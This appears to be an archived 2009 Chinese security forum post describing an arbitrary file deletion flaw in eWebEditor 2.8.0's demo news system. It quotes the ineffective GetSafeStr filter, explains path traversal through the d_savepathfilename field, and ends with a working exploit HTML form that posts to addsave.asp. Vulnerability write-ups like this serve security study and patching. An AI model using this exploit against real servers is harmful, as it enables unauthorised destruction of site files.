@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Ewebeditor2.8.0最终版删除任意文件漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Ewebeditor2.8.0最终版删除任意文件漏洞</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2009-02-13 10:10:01
+
+<br>
+
+浏览：3077
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Ewebeditor2.8.0最终版删除任意文件漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2009-02-13 10:10:01</span>
+<span class="meta_comments"><a href="articles-1300.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3077</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">这个漏洞可以很鸡肋，也可以很致命，关键看你怎么利用！<br>
+<br>
+此漏洞存在于Example\NewsSystem目录下的delete.asp文件中，这是ewebeditor的测试页面，无须登陆可以直接进入，看这些代码：<div id="code0"><pre><code class="vb">' 把带"|"的字符串转为数组<br>
+Dim aSavePathFileName<br>
+aSavePathFileName = Split(sSavePathFileName, "|")<br>
+' 删除新闻相关的文件，从文件夹中<br>
+Dim i<br>
+For i = 0 To UBound(aSavePathFileName)<br>
+' 按路径文件名删除文件<br>
+Call DoDelFile(aSavePathFileName(i))<br>
+Next</code></pre></div>而aSavePathFileName是前面从数据库取出来的：<div id="code1"><pre><code class="vb">sSavePathFileName = oRs("D_SavePathFileName")</code></pre></div>看看D_SavePathFileName是怎么添加到数据库里的，在addsave.asp(modifysave.asp)里：<div id="code2"><pre><code class="vb">sSavePathFileName = GetSafeStr(Request.Form("d_savepathfilename"))<br>
+...<br>
+oRs("D_SavePathFileName") = sSavePathFileName</code></pre></div>居然过滤了，是GetSafeStr函数，再看看这个函数，在Startup.asp里：<div id="code3"><pre><code class="vb">Function GetSafeStr(str)<br>
+GetSafeStr = Replace(Replace(Replace(Trim(str), "'", ""), Chr(34), ""), ";", "")<br>
+End Function</code></pre></div>无语，这不是过滤字符型注入的函数么？放这里什么用也没有啊！既然路径没有过滤，那就可以直接定义了，构造一个提交页面，其中d_savepathfilename自己任意赋值(要删除多个文件，用|隔开即可)。试试../../eWebEditor.asp，提交后删除该新闻，于是主目录下的eWebEditor.asp不见了！<br>
+<br>
+下面给出利用的htm：<div id="code4"><pre><code class="vb">&lt;HTML&gt;&lt;HEAD&gt;&lt;TITLE&gt;eWebEditor删除文件 by:oldjun([url]http://www.oldjun.com[/url])&lt;/TITLE&gt;<br>
+&lt;style&gt;body,p,td,input {font-size:9pt}&lt;/style&gt;<br>
+&lt;/HEAD&gt;&lt;BODY&gt;&lt;a href='list.asp'&gt;新闻列表&lt;/a&gt; | &lt;a href='add.asp'&gt;增加新闻&lt;/a&gt;<br>
+<br>
+&lt;b&gt;增加新闻&lt;/b&gt;<br>
+<br>
+&lt;form action="http://127.0.0.1/editor/Example/NewsSystem/addsave.asp" <br>
+method="post" name="myform"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;input type=hidden name=d_originalfilename&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;input type=hidden name=d_savefilename&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;table cellspacing=3 align=center&gt;<br>
+&lt;tr&gt;&lt;td&gt;要删的文件(相对路径就可以了)：&lt;/td&gt;<br>
+&lt;td&gt;&lt;input type="text" name="d_savepathfilename" value="" size="90"&gt;&lt;/td&gt;<br>
+&lt;/tr&gt;<br>
+&lt;tr&gt;&lt;td&gt;新闻标题(随便填)：&lt;/td&gt;<br>
+&lt;td&gt;&lt;input type="text" name="d_title" value="" size="90"&gt;&lt;/td&gt;<br>
+&lt;/tr&gt;<br>
+&lt;tr&gt;&lt;td&gt;标题图片：&lt;/td&gt;<br>
+&lt;td&gt;&lt;select name="d_picture" size=1&gt;&lt;option value=''&gt;无&lt;/option&gt;&lt;/select&gt;<br>
+ 当编辑区有插入图片时，将自动填充此下拉框&lt;/td&gt;<br>
+&lt;/tr&gt;<br>
+&lt;tr&gt;&lt;td&gt;新闻内容(随便填)：&lt;/td&gt;<br>
+&lt;td&gt;&lt;textarea name="d_content"&gt;&lt;/textarea&gt;&lt;/td&gt;<br>
+&lt;/tr&gt;<br>
+&lt;/table&gt;<br>
+<br>
+&lt;input type=submit name=btnSubmit value=" 提 交 "&gt; <br>
+&lt;input type=reset name=btnReset value=" 重 填 "&gt;<br>
+&lt;/form&gt;<br>
+&lt;/BODY&gt;&lt;/HTML&gt;</code></pre></div>删除文件漏洞一般是配合其他漏洞使用的，比如目录遍历！</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
